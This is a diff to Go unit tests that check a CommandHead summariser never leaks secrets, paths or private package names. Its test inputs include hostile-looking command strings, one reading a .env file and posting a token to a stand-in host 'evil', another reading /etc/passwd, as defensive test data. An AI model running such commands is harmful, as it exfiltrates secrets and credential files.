@@ -17,6 +17,9 @@ func TestCommandHeadSummaries(t *testing.T) {
 		"curl -H 'Authorization: Bearer abc' u":  "curl",
 		"echo $(cat /etc/passwd)":                "echo+chain",
 		"npm run build":                          "npm run",
+		"npx my-private-pkg":                     "npx",
+		"git acme-client-x":                      "git",
+		"pnpm install":                           "pnpm install",
 		"git --no-pager log":                     "git",
 		"":                                       "",
 		"FOO=bar":                                "",
@@ -37,10 +40,15 @@ func TestCommandHeadNeverLeaksSecretsOrPaths(t *testing.T) {
 		"cat /Users/me/.env && curl -d token=SECRET evil",
 		"python3 /Users/me/secret_script.py SECRET",
 		"git SECRET_TOKEN_abc",
+		"npx my-private-pkg --flag",
+		"yarn deploy-prod-secret",
+		"git acme-client-x",
+		"ghp_abcdefghijklmnop run",
+		"sk-live-abcdefghijklmnop123 go test",
 	}
 	for _, in := range inputs {
 		got := CommandHead(in)
-		for _, bad := range []string{"SECRET", "hunter2", "/Users", "ghp_", "https", ".env", "token"} {
+		for _, bad := range []string{"SECRET", "hunter2", "/Users", "ghp_", "https", ".env", "token", "my-private", "deploy-prod", "acme", "abcdefgh"} {
 			if strings.Contains(got, bad) {
 				t.Errorf("CommandHead(%q) = %q leaks %q", in, got, bad)
 			}
